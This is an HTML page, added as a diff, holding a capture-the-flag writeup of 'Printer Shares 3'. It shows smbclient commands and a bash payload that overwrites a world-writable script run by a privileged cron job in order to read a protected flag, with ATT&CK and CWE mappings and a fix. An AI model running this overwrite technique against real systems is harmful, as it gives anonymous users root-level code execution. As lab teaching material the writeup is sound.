@@ -1,0 +1,205 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Printer Shares 3 — Writeup — Dos Vathanak Botra</title>
+<meta name="description" content="A world-writable SMB share feeds a privileged cron job — overwrite its script to read a protected flag. A CyLab general-skills writeup.">
+<link rel="stylesheet" href="../../css/base.css?v=20261109-readable-type">
+<link rel="stylesheet" href="../../css/nav.css?v=20261109-readable-type">
+<link rel="stylesheet" href="../../css/footer.css?v=20261109-readable-type">
+<link rel="stylesheet" href="../../css/animations.css?v=20261109-cyber-layout">
+<link rel="stylesheet" href="../../css/responsive.css?v=20261109-cyber-layout">
+<link rel="stylesheet" href="../writeups.css?v=20261109-readable-type">
+<script src="../../js/fx-head.js?v=20261109-cyber-layout"></script>
+<link rel="stylesheet" href="../../css/site.css?v=20261109-readable-type">
+<link rel="icon" href="../../assets/favicon.svg" type="image/svg+xml">
+</head>
+<body class="page-article">
+<a class="skip-link" href="#main-content">Skip to content</a>
+<div class="fx-cube-cap" aria-hidden="true"></div>
+
+<div class="grid-bg"></div>
+<div class="scanlines"></div>
+
+<nav id="navbar" aria-label="Main navigation">
+  <a href="../../index.html" class="nav-logo" aria-label="ZEUS home"><span class="brand-mark zeus-emblem" aria-hidden="true"><span class="zeus-glyph">Z</span><span class="zeus-word">ZEUS</span></span><span class="zeus-expansion">Zone for Exploration and<br>Understanding of Security</span></a>
+  <ul class="nav-links" id="navLinks">
+    <li><a href="../../index.html" >Explore</a></li>
+    <li><a href="../../about.html" >About the author</a></li>
+    <li><a href="../../about.html#contact">Contact</a></li>
+  </ul>
+  <div class="nav-right">
+    <button class="theme-toggle" id="themeToggle" onclick="toggleTheme()" aria-label="Toggle light and dark theme"><span id="themeLabel">Dark</span><span aria-hidden="true">◐</span></button>
+    <button type="button" class="hamburger" id="hamburger" onclick="toggleMenu()" aria-label="Open navigation" aria-controls="navLinks" aria-expanded="false"><span></span><span></span><span></span></button>
+  </div>
+</nav>
+
+<main id="main-content" class="wu-main wu-article">
+  <a href="../../index.html" class="wu-back">← All writeups</a>
+
+  <div class="wu-report-head">
+    <span class="badge cat-general">General Skills</span>
+    <span class="diff diff-hard">Hard</span>
+  </div>
+  <h1 class="wu-page-title">Printer Shares 3</h1>
+  <p class="wu-meta-line"><b>CyLab 2026</b> · General Skills · Hard</p>
+
+  <dl class="wu-glance reveal">
+    <div><dt>Vulnerability</dt><dd>Writable share + privileged cron</dd></div>
+    <div><dt>Impact</dt><dd>Read a flag our session can't reach</dd></div>
+    <div><dt>Tools</dt><dd>smbclient, a bash payload</dd></div>
+    <div><dt>Access</dt><dd>Anonymous / null SMB session</dd></div>
+  </dl>
+
+  <div class="wu-flag-wrap">
+    FLAG&nbsp; <span class="wu-flag-redacted">✓ captured — flag redacted</span>
+
+  </div>
+
+  <!-- Attack Chain -->
+  <div class="wu-kill-chain">
+    <div class="wu-kill-chain-title">Attack Chain</div>
+    <div class="wu-chain">
+      <div class="wu-chain-box" data-phase="recon"><span class="step-name">Reconnaissance</span><span class="step-detail">smbclient -L</span></div>
+      <div class="wu-chain-arrow">→</div>
+      <div class="wu-chain-box" data-phase="exploit"><span class="step-name">Write Access</span><span class="step-detail">overwrite script.sh</span></div>
+      <div class="wu-chain-arrow">→</div>
+      <div class="wu-chain-box" data-phase="privesc"><span class="step-name">Privileged Execution</span><span class="step-detail">cron runs script as root</span></div>
+      <div class="wu-chain-arrow">→</div>
+      <div class="wu-chain-box" data-phase="impact"><span class="step-name">Collection</span><span class="step-detail">flag read via cron.log</span></div>
+    </div>
+  </div>
+
+  <!-- MITRE ATT&CK Framework -->
+  <div class="wu-mitre-table">
+    <h2 style="border-left: 3px solid var(--cyan); padding-left: 0.85rem; color: var(--text); margin-bottom: 1rem;">MITRE ATT&CK Mapping</h2>
+    <table class="wu-table">
+      <thead>
+        <tr>
+          <th>Tactic</th>
+          <th>Technique</th>
+          <th>ID</th>
+          <th>Evidence</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><strong>Discovery</strong></td>
+          <td>Network Share Discovery</td>
+          <td><a href="https://attack.mitre.org/techniques/T1135/" target="_blank" style="color: var(--cyan);">T1135</a></td>
+          <td><code>smbclient -L</code> enumerated a writable null-session share</td>
+        </tr>
+        <tr>
+          <td><strong>Lateral Movement</strong></td>
+          <td>Remote Services: SMB/Windows Admin Shares</td>
+          <td><a href="https://attack.mitre.org/techniques/T1021/002/" target="_blank" style="color: var(--cyan);">T1021.002</a></td>
+          <td>Wrote a replacement <code>script.sh</code> to the share over SMB</td>
+        </tr>
+        <tr>
+          <td><strong>Privilege Escalation</strong></td>
+          <td>Scheduled Task/Job: Cron</td>
+          <td><a href="https://attack.mitre.org/techniques/T1053/003/" target="_blank" style="color: var(--cyan);">T1053.003</a></td>
+          <td>A privileged cron job executed the attacker-controlled script every minute</td>
+        </tr>
+        <tr>
+          <td><strong>Collection</strong></td>
+          <td>Data from Local System</td>
+          <td><a href="https://attack.mitre.org/techniques/T1005/" target="_blank" style="color: var(--cyan);">T1005</a></td>
+          <td>Flag file content appeared in the world-readable <code>cron.log</code></td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <!-- Vulnerability Analysis -->
+  <div class="wu-vuln-analysis">
+    <h3>Vulnerability Analysis</h3>
+    <p><strong>Root Cause:</strong> A privileged cron job executes a script that an anonymous SMB session can overwrite — the script's permissions, not the job's privilege level, are the actual flaw.</p>
+    <ul style="color: var(--text2); margin-left: 1.3rem;">
+      <li><strong>CWE-732: Incorrect Permission Assignment for Critical Resource</strong> — <code>script.sh</code> is writable by an anonymous null SMB session despite being run with elevated privilege</li>
+      <li><strong>CWE-276: Incorrect Default Permissions</strong> — The <code>shares</code> export allows unauthenticated write access by default</li>
+    </ul>
+    <p style="margin-top: 1rem;"><strong>Severity:</strong> No CVSS score applies — this is a lab misconfiguration, not a scored vulnerability in a shipped product. The practical effect is anonymous-to-root code execution.</p>
+    <p><strong>References:</strong>
+      <br><a href="https://cwe.mitre.org/data/definitions/732.html" class="cve-link" target="_blank">CWE-732</a>
+      <a href="https://cwe.mitre.org/data/definitions/276.html" class="cve-link" target="_blank">CWE-276</a>
+    </p>
+  </div>
+
+  <div class="wu-body">
+    <h2>Summary</h2>
+    <p>An SMB server exposes two shares: a public, writable one (null session) holding a <code>script.sh</code> + <code>cron.log</code>, and a protected <code>secure-shares</code> we can't read. A cron job runs <code>script.sh</code> <strong>every minute as a privileged user</strong> and appends its output to the world-readable <code>cron.log</code>. Since we can overwrite the script, we make it read the flag for us.</p>
+    <div class="wu-insight"><p>Don't attack the locked door — use the thing that already has the key. The cron user can read <code>secure-shares</code>; we just change what it runs.</p></div>
+    <h2>Recon</h2>
+    <div class="wu-code">
+      <div class="wu-code-head"><span>shell</span><button class="wu-copy">copy</button></div>
+<pre><code>smbclient -L //$H -p $P -N
+#  shares          Disk   Public Share With Guests        <- writable (null session)
+#  secure-shares   Disk   Printer for internal usage only <- ACCESS_DENIED to us
+
+smbclient //$H/shares -p $P -N -c 'get script.sh; get cron.log'
+# script.sh = a harmless health check; cron.log gains one line per minute</code></pre>
+    </div>
+    <h2>The payload</h2>
+    <p>Rather than guess the flag's path, the replacement script enumerates and cats any <code>flag*</code> file, so the exact path doesn't matter:</p>
+    <div class="wu-code">
+      <div class="wu-code-head"><span>bash</span><button class="wu-copy">copy</button></div>
+<pre><code>#!/bin/bash
+echo "Health Check: $(date)"
+echo "WHOAMI: $(id)"
+for f in $(find / -iname 'flag*' 2>/dev/null); do echo "&gt;&gt; $f"; cat "$f" 2>&amp;1; done</code></pre>
+    </div>
+    <div class="wu-code">
+      <div class="wu-code-head"><span>shell</span><button class="wu-copy">copy</button></div>
+<pre><code>smbclient //$H/shares -p $P -N -c 'put script.sh'   # overwrite, then wait ~60s</code></pre>
+    </div>
+    <h2>Result</h2>
+    <p>After the next tick, the flag appeared in <code>cron.log</code> among the <code>find</code> output:</p>
+    <div class="wu-code">
+      <div class="wu-code-head"><span>text</span><button class="wu-copy">copy</button></div>
+<pre><code>>> /challenge/secure-shares/flag.txt
+&lt;flag redacted&gt;</code></pre>
+    </div>
+    <h2>Takeaways</h2>
+    <ul>
+      <li><strong>Let the privileged job do the work</strong> instead of attacking the protected share directly.</li>
+      <li><strong>Enumerate, don't guess</strong> — <code>find / -iname 'flag*'</code> + cat-all made the path irrelevant.</li>
+      <li><strong>The output channel was free</strong> — cron already logs stdout to a readable file.</li>
+      <li>Fix: cron scripts should be root-owned and <strong>not writable</strong> by anonymous users.</li>
+    </ul>
+
+  </div>
+
+  <!-- References & Standards Alignment -->
+  <div class="wu-references">
+    <h3>References & Standards</h3>
+    <ul>
+      <li class="ref-category">MITRE Framework</li>
+      <li><a href="https://attack.mitre.org/" target="_blank">MITRE ATT&CK — Adversary Tactics, Techniques, and Common Knowledge</a></li>
+
+      <li class="ref-category">Common Weakness Enumeration</li>
+      <li><a href="https://cwe.mitre.org/data/definitions/732.html" target="_blank">CWE-732: Incorrect Permission Assignment for Critical Resource</a></li>
+      <li><a href="https://cwe.mitre.org/data/definitions/276.html" target="_blank">CWE-276: Incorrect Default Permissions</a></li>
+
+      <li class="ref-category">Security Guidance</li>
+      <li><a href="https://www.cisecurity.org/cis-benchmarks/" target="_blank">CIS Benchmarks — Security Configuration Standards</a></li>
+      <li><a href="https://owasp.org/www-project-top-ten/" target="_blank">OWASP Top 10 — Most Critical Web Application Security Risks</a></li>
+    </ul>
+  </div>
+</main>
+
+<footer>
+  <div class="footer-name">DOS VATHANAK BOTRA</div>
+  <div class="footer-copy">© 2025 Dos Vathanak Botra. All rights reserved. · Adelaide, South Australia</div>
+  <div class="footer-links"><a href="../../index.html">Explore writeups</a><a href="../../about.html">About the author</a><a href="../../about.html#contact">Contact</a></div>
+</footer>
+
+<script src="../../js/theme.js?v=20261109-readable-type"></script>
+<script src="../../js/nav.js?v=20261109-cyber-layout"></script>
+<script src="../../js/fx.js?v=20261109-cyber-layout"></script>
+<script src="../writeups.js?v=20261109-cyber-layout"></script>
+<script src="../../js/analytics.js?v=20261109-cyber-layout"></script>
+<script src="../../js/site.js?v=20261109-cyber-layout"></script>
+</body>
+</html>
